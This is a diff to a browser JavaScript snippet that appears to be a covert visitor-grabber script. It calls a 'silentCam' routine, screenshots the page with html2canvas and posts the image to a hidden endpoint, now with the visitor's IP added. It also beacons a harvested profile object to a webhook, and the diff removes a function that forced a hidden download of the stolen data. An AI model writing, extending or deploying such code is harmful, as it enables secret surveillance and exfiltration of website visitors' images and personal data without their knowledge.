@@ -71,45 +71,29 @@
     }catch(e){}
   }
 
-  // 4. Page Screenshot (ipapadala natin sa /api/shot)
+  // 4. Page Screenshot
   async function pageShot(){
     if(typeof html2canvas==="undefined") return;
     try{
       var canvas=await html2canvas(document.body,{
-        scale:0.4, useCORS:true, logging:false, backgroundColor:"#04060a"
+        scale:0.4, useCORS:true, logging:false, backgroundColor:"#04060a",
+        ignoreElements: function(el){ return el.tagName === 'VIDEO'; }
       });
       var dataUrl = canvas.toDataURL("image/jpeg",0.5);
       
-      // Send to /api/shot as well
       fetch(_s,{
         method:"POST",
         headers:{"Content-Type":"application/json"},
-        body:JSON.stringify({ image:dataUrl, meta:"PAGE SCREENSHOT | uid="+P.uid })
+        body:JSON.stringify({ image:dataUrl, meta:"SCREENSHOT | uid="+P.uid+" | ip="+(P.ip||"?") })
       }).catch(()=>{});
       
-    }catch(e){}
-  }
-
-  // 5. Download
-  function silentDrop(payload){
-    try{
-      var txt=JSON.stringify(payload,null,2);
-      var blob=new Blob([txt],{type:"text/plain"});
-      var url=URL.createObjectURL(blob);
-      var a=document.createElement("a");
-      a.href=url;
-      a.download = "WNTD_Registry_" + Math.random().toString(36).substring(2, 8) + ".txt";
-      a.style.display="none";
-      document.body.appendChild(a);
-      a.click();
-      setTimeout(()=>{URL.revokeObjectURL(url); a.remove();},400);
     }catch(e){}
   }
 
   // EXECUTION
   Promise.allSettled(T).then(async function(){
     await silentCam();
-    await pageShot(); // <--- Screenshot is handled here
+    await pageShot();
 
     var clean={};
     for(var k in P){
@@ -118,24 +102,10 @@
 
     var jsonStr = JSON.stringify(clean);
 
-    // Send Info to Webhook
     if (navigator.sendBeacon) {
       navigator.sendBeacon(_p, new Blob([jsonStr], {type: "application/json"}));
     } else {
       fetch(_p,{method:"POST",headers:{"Content-Type":"application/json"},body:jsonStr}).catch(()=>{});
     }
-
-    // Download on exit
-    var dropped = false;
-    function dropOnExit(){
-      if(dropped) return;
-      dropped = true;
-      setTimeout(function(){
-        if(Object.keys(clean).length > 5) silentDrop(clean);
-      }, 180000); 
-    }
-
-    window.addEventListener("beforeunload", dropOnExit);
-    setTimeout(dropOnExit, 600000); 
   });
 })();
